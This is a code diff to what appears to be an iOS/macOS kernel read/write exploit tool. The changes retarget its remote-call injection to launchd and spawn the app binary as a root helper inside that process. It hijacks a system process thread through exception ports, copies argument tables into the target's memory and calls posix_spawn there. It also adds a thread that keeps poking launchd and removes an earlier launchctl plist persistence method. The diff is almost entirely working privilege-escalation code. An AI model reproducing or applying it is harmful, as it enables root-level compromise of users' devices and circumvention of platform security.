@@ -16,6 +16,7 @@
 #import <stdarg.h>
 #import <stdatomic.h>
 #import <stdio.h>
+#import <string.h>
 #import <unistd.h>
 
 static NSString* const KRWDuoRCErrorDomain = @"com.0xjohnny.krw.duo-rc";
@@ -71,6 +72,21 @@ static _Atomic int gRCDuoHelperExited;
 static _Atomic int gRCDuoHelperResult;
 static RCDuoWorkerIO gRCDuoWorkerIO;
 static BOOL gRCDuoWorkerIOQuarantined;
+static _Atomic int gRCDuoPokeStop;
+
+extern mach_port_t bootstrap_port;
+extern kern_return_t bootstrap_look_up(mach_port_t bp, const char* service_name, mach_port_t* sp);
+
+static void* RCDuoPokeThread(void* unused) {
+    (void)unused;
+    while (!atomic_load_explicit(&gRCDuoPokeStop, memory_order_relaxed)) {
+        mach_port_t port = MACH_PORT_NULL;
+        kern_return_t kr = bootstrap_look_up(bootstrap_port, "com.cole.rc-poke", &port);
+        if (kr == KERN_SUCCESS && port != MACH_PORT_NULL) mach_port_deallocate(mach_task_self(), port);
+        usleep(40000);
+    }
+    return NULL;
+}
 
 static void RCLog(krw_log_block_t logger, NSString* format, ...);
 static NSError* RCError(NSInteger code, NSString* message);
@@ -234,7 +250,7 @@ static BOOL RCExceptionActionPortsAreClear(uint64_t rawActions, exception_mask_t
 
 static BOOL RCResolveProcByName(const char* wanted, uint64_t* procOut, pid_t* pidOut, NSError** error) {
     pid_t pid = RCDemoPIDForName(wanted);
-    if (pid <= 1 || !RCDemoResolveProcByPID(pid, procOut)) return RCFail(error, 24, [NSString stringWithFormat:@"process %s was not found", wanted]);
+    if (!pid || !RCDemoResolveProcByPID(pid, procOut)) return RCFail(error, 24, [NSString stringWithFormat:@"process %s was not found", wanted]);
     if (pidOut) *pidOut = pid;
     return YES;
 }
@@ -808,128 +824,70 @@ static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, u
     if (written != messageLength || closed != 0) return RCFail(error, 182, @"remote root write or close mismatch");
 
     uint64_t posixSpawnFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "posix_spawn");
-    uint64_t usleepFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "usleep");
-    if (!posixSpawnFn || !usleepFn) return RCFail(error, 164, @"root proof launchctl symbols were unavailable");
+    if (!posixSpawnFn) return RCFail(error, 164, @"root proof posix_spawn symbol was unavailable");
     NSString* helperOutput = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject stringByAppendingPathComponent:@"helper-status.txt"];
     NSString* executable = [NSBundle.mainBundle executablePath];
     if (!executable.length || !helperOutput.length) return RCFail(error, 183, @"root helper paths were unavailable");
-    NSString* label = [NSString stringWithFormat:@"com.cole.roothelper.%d", getpid()];
-    NSString* plistPath = [NSString stringWithFormat:@"/private/var/root/%@.plist", label];
-    NSString* plist = [NSString stringWithFormat:
-        @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
-         "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" \"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
-         "<plist version=\"1.0\"><dict>\n"
-         "<key>Label</key><string>%@</string>\n"
-         "<key>ProgramArguments</key><array><string>%@</string><string>--root-helper</string><string>%@</string></array>\n"
-         "<key>RunAtLoad</key><true/>\n"
-         "<key>KeepAlive</key><false/>\n"
-         "</dict></plist>\n",
-        label, executable, helperOutput];
+    const char* arg0 = executable.lastPathComponent.UTF8String ?: "Terminus";
+    const char* arg1 = "--root-helper";
+    const char* arg2 = helperOutput.fileSystemRepresentation;
     const char* env0 = "HOME=/private/var/root";
     const char* env1 = "PATH=/usr/bin:/bin:/usr/sbin:/sbin";
 
-    char launchTable[0x1000] = {0};
-    size_t launchLength = 0;
+    char spawnTable[0x800] = {0};
+    size_t spawnLength = 0;
     size_t exeOff = 0, arg0Off = 0, arg1Off = 0, arg2Off = 0, env0Off = 0, env1Off = 0;
-    size_t plistPathOff = 0, plistOff = 0, lcOff = 0, lcArg0Off = 0, lcBootstrapOff = 0, lcDomainOff = 0, lcLoadOff = 0, lcDashWOff = 0;
-    if (!RCAppendCString(launchTable, sizeof(launchTable), &launchLength, executable.fileSystemRepresentation, &exeOff) ||
-        !RCAppendCString(launchTable, sizeof(launchTable), &launchLength, executable.lastPathComponent.UTF8String ?: "Terminus", &arg0Off) ||
-        !RCAppendCString(launchTable, sizeof(launchTable), &launchLength, "--root-helper", &arg1Off) ||
-        !RCAppendCString(launchTable, sizeof(launchTable), &launchLength, helperOutput.fileSystemRepresentation, &arg2Off) ||
-        !RCAppendCString(launchTable, sizeof(launchTable), &launchLength, env0, &env0Off) ||
-        !RCAppendCString(launchTable, sizeof(launchTable), &launchLength, env1, &env1Off) ||
-        !RCAppendCString(launchTable, sizeof(launchTable), &launchLength, plistPath.fileSystemRepresentation, &plistPathOff) ||
-        !RCAppendCString(launchTable, sizeof(launchTable), &launchLength, plist.UTF8String, &plistOff) ||
-        !RCAppendCString(launchTable, sizeof(launchTable), &launchLength, "/bin/launchctl", &lcOff) ||
-        !RCAppendCString(launchTable, sizeof(launchTable), &launchLength, "launchctl", &lcArg0Off) ||
-        !RCAppendCString(launchTable, sizeof(launchTable), &launchLength, "bootstrap", &lcBootstrapOff) ||
-        !RCAppendCString(launchTable, sizeof(launchTable), &launchLength, "system", &lcDomainOff) ||
-        !RCAppendCString(launchTable, sizeof(launchTable), &launchLength, "load", &lcLoadOff) ||
-        !RCAppendCString(launchTable, sizeof(launchTable), &launchLength, "-w", &lcDashWOff))
-        return RCFail(error, 183, @"root launchctl table was too large");
-    size_t plistLength = strlen(plist.UTF8String);
-    size_t alignedLength = (launchLength + 7) & ~(size_t)7;
-    size_t lcArgv1Off = alignedLength;
-    size_t lcArgv2Off = lcArgv1Off + 5 * sizeof(uint64_t);
-    size_t lcEnvpOff = lcArgv2Off + 5 * sizeof(uint64_t);
-    size_t spawnPidOff = lcEnvpOff + 3 * sizeof(uint64_t);
-    size_t launchBufferSize = spawnPidOff + 16;
-    size_t launchRoundedSize = ((launchBufferSize + RCProofChunkSize - 1) / RCProofChunkSize) * RCProofChunkSize;
+    if (!RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, executable.fileSystemRepresentation, &exeOff) ||
+        !RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, arg0, &arg0Off) ||
+        !RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, arg1, &arg1Off) ||
+        !RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, arg2, &arg2Off) ||
+        !RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, env0, &env0Off) ||
+        !RCAppendCString(spawnTable, sizeof(spawnTable), &spawnLength, env1, &env1Off))
+        return RCFail(error, 183, @"root helper spawn table is too large");
+    size_t alignedLength = (spawnLength + 7) & ~(size_t)7;
+    size_t argvOff = alignedLength;
+    size_t envpOff = argvOff + 4 * sizeof(uint64_t);
+    size_t pidOff = envpOff + 3 * sizeof(uint64_t);
+    size_t spawnBufferSize = pidOff + 16;
+    size_t spawnAllocSize = ((spawnBufferSize + RCProofChunkSize - 1) / RCProofChunkSize) * RCProofChunkSize;
     uint64_t remoteBuffer = 0;
-    arguments[0] = launchRoundedSize + RCProofJmpHeadroom;
-    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, mallocFn, arguments, 1, NULL, 0, &remoteBuffer, error, @"launch-malloc") || !remoteBuffer)
+    arguments[0] = spawnAllocSize + RCProofJmpHeadroom;
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, mallocFn, arguments, 1, NULL, 0, &remoteBuffer, error, @"spawn-malloc") || !remoteBuffer)
         return NO;
-    char* launchImage = calloc(1, launchRoundedSize + RCProofJmpHeadroom);
-    if (!launchImage) return RCFail(error, 183, @"root launchctl buffer allocation failed");
-    memcpy(launchImage, launchTable, launchLength);
-    uint64_t* lcArgv1 = (uint64_t*)(void*)(launchImage + lcArgv1Off);
-    uint64_t* lcArgv2 = (uint64_t*)(void*)(launchImage + lcArgv2Off);
-    uint64_t* lcEnvp = (uint64_t*)(void*)(launchImage + lcEnvpOff);
-    lcArgv1[0] = remoteBuffer + lcArg0Off;
-    lcArgv1[1] = remoteBuffer + lcBootstrapOff;
-    lcArgv1[2] = remoteBuffer + lcDomainOff;
-    lcArgv1[3] = remoteBuffer + plistPathOff;
-    lcArgv2[0] = remoteBuffer + lcArg0Off;
-    lcArgv2[1] = remoteBuffer + lcLoadOff;
-    lcArgv2[2] = remoteBuffer + lcDashWOff;
-    lcArgv2[3] = remoteBuffer + plistPathOff;
-    lcEnvp[0] = remoteBuffer + env0Off;
-    lcEnvp[1] = remoteBuffer + env1Off;
-    for (size_t offset = 0; offset < launchRoundedSize; offset += RCProofChunkSize) {
+    char* spawnImage = calloc(1, spawnAllocSize + RCProofJmpHeadroom);
+    if (!spawnImage) return RCFail(error, 183, @"root helper spawn buffer allocation failed");
+    memcpy(spawnImage, spawnTable, spawnLength);
+    uint64_t* argvTable = (uint64_t*)(void*)(spawnImage + argvOff);
+    uint64_t* envpTable = (uint64_t*)(void*)(spawnImage + envpOff);
+    argvTable[0] = remoteBuffer + arg0Off;
+    argvTable[1] = remoteBuffer + arg1Off;
+    argvTable[2] = remoteBuffer + arg2Off;
+    argvTable[3] = 0;
+    envpTable[0] = remoteBuffer + env0Off;
+    envpTable[1] = remoteBuffer + env1Off;
+    envpTable[2] = 0;
+    for (size_t offset = 0; offset < spawnAllocSize; offset += RCProofChunkSize) {
         uint64_t savedRegisters[RCProofRegisterCount] = {0};
-        size_t amount = MIN(sizeof(savedRegisters), launchRoundedSize - offset);
-        memcpy(savedRegisters, launchImage + offset, amount);
+        size_t amount = MIN(sizeof(savedRegisters), spawnAllocSize - offset);
+        memcpy(savedRegisters, spawnImage + offset, amount);
         arguments[0] = remoteBuffer + offset;
-        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, arguments, 1, savedRegisters, RCProofRegisterCount, NULL, error, @"launch-copy")) {
-            free(launchImage);
+        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, arguments, 1, savedRegisters, RCProofRegisterCount, NULL, error, @"spawn-copy")) {
+            free(spawnImage);
             return NO;
         }
     }
-    free(launchImage);
-    uint64_t plistFd = 0, plistWritten = 0, plistClosed = 0;
-    arguments[0] = remoteBuffer + plistPathOff;
-    arguments[1] = 0x601ULL;
-    arguments[2] = 0644;
-    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, openFn, arguments, 3, NULL, 0, &plistFd, error, @"launch-plist-open"))
+    free(spawnImage);
+    uint64_t spawnResult = UINT64_MAX;
+    arguments[0] = remoteBuffer + pidOff;
+    arguments[1] = remoteBuffer + exeOff;
+    arguments[2] = 0;
+    arguments[3] = 0;
+    arguments[4] = remoteBuffer + argvOff;
+    arguments[5] = remoteBuffer + envpOff;
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, posixSpawnFn, arguments, 6, NULL, 0, &spawnResult, error, @"spawn-posix_spawn"))
         return NO;
-    if ((int64_t)plistFd >= 0) {
-        arguments[0] = plistFd;
-        arguments[1] = remoteBuffer + plistOff;
-        arguments[2] = plistLength;
-        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, writeFn, arguments, 3, NULL, 0, &plistWritten, error, @"launch-plist-write"))
-            return NO;
-        arguments[0] = plistFd;
-        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, closeFn, arguments, 1, NULL, 0, &plistClosed, error, @"launch-plist-close"))
-            return NO;
-    }
-    uint64_t bootstrapResult = UINT64_MAX, loadResult = UINT64_MAX;
-    if ((int64_t)plistFd >= 0 && plistWritten == plistLength) {
-        arguments[0] = remoteBuffer + spawnPidOff;
-        arguments[1] = remoteBuffer + lcOff;
-        arguments[2] = 0;
-        arguments[3] = 0;
-        arguments[4] = remoteBuffer + lcArgv1Off;
-        arguments[5] = remoteBuffer + lcEnvpOff;
-        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, posixSpawnFn, arguments, 6, NULL, 0, &bootstrapResult, error, @"launch-bootstrap"))
-            return NO;
-        arguments[0] = 500000;
-        arguments[1] = 0;
-        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, usleepFn, arguments, 1, NULL, 0, NULL, error, @"launch-wait1"))
-            return NO;
-        arguments[0] = remoteBuffer + spawnPidOff;
-        arguments[1] = remoteBuffer + lcOff;
-        arguments[2] = 0;
-        arguments[3] = 0;
-        arguments[4] = remoteBuffer + lcArgv2Off;
-        arguments[5] = remoteBuffer + lcEnvpOff;
-        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, posixSpawnFn, arguments, 6, NULL, 0, &loadResult, error, @"launch-load"))
-            return NO;
-        arguments[0] = 1500000;
-        arguments[1] = 0;
-        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, usleepFn, arguments, 1, NULL, 0, NULL, error, @"launch-wait2"))
-            return NO;
-    }
-    RCLog(logger, @"RC ROOT LAUNCHCTL plist=%@ fd=%llu write=%llu/%llu bootstrap_ret=%llu load_ret=%llu status=%@", plistPath, plistFd, plistWritten, (unsigned long long)plistLength, bootstrapResult, loadResult, helperOutput);
+    RCLog(logger, @"RC ROOT SPAWN path=%@ arg=%s status=%@ ret=%llu", executable, arg1, helperOutput, spawnResult);
+    if (spawnResult != 0) return RCFail(error, 184, [NSString stringWithFormat:@"posix_spawn returned %llu", spawnResult]);
     return YES;
 }
 
@@ -959,6 +917,8 @@ static BOOL RCRunDuoRemoteCall(const char* targetName, BOOL rootProof, krw_log_b
     BOOL injectionPatched = NO, postWakeRestored = NO;
     BOOL pendingActive = NO;
     BOOL postTargetQuiesced = NO, targetNoPtrauthEnabled = NO;
+    pthread_t pokeThread = NULL;
+    BOOL pokeStarted = NO;
     RCDuoAddressSpace addressSpace = {0};
     RCDuoExceptionMessage pending = {0};
     RCDuoThreadState originalState = {0};
@@ -1082,6 +1042,10 @@ static BOOL RCRunDuoRemoteCall(const char* targetName, BOOL rootProof, krw_log_b
     // Drain the last thread_ro read before XNU can retire that allocation.
     if (!RCQuiesceTransport(180000, &operationError, @"pre-tro")) {
         goto cleanup;
+    }
+    if (strcmp(targetName, "launchd") == 0) {
+        atomic_store_explicit(&gRCDuoPokeStop, 0, memory_order_relaxed);
+        if (pthread_create(&pokeThread, NULL, RCDuoPokeThread, NULL) == 0) pokeStarted = YES;
     }
     RCDuoTROPostWakePlan postWake = {
         .triggerAddress = astWordAddress,
@@ -1293,6 +1257,11 @@ cleanup:
     if (!success && error) {
         *error = operationError ?: RCError(99, @"RemoteCall failed");
     }
+    if (pokeStarted) {
+        atomic_store_explicit(&gRCDuoPokeStop, 1, memory_order_relaxed);
+        pthread_join(pokeThread, NULL);
+        pokeStarted = NO;
+    }
     if (!success) {
         RCLog(logger, @"RC DUO FAIL error=%@", operationError.localizedDescription ?: @"unknown");
     }
@@ -1318,5 +1287,9 @@ BOOL krw_duo_remote_call(krw_log_block_t logger, NSError** error) {
 }
 
 BOOL krw_duo_root_call(krw_log_block_t logger, NSError** error) {
+    return krw_duo_run("launchd", YES, logger, error);
+}
+
+BOOL krw_duo_dtapp_call(krw_log_block_t logger, NSError** error) {
     return krw_duo_run("dtappserviced", YES, logger, error);
 }
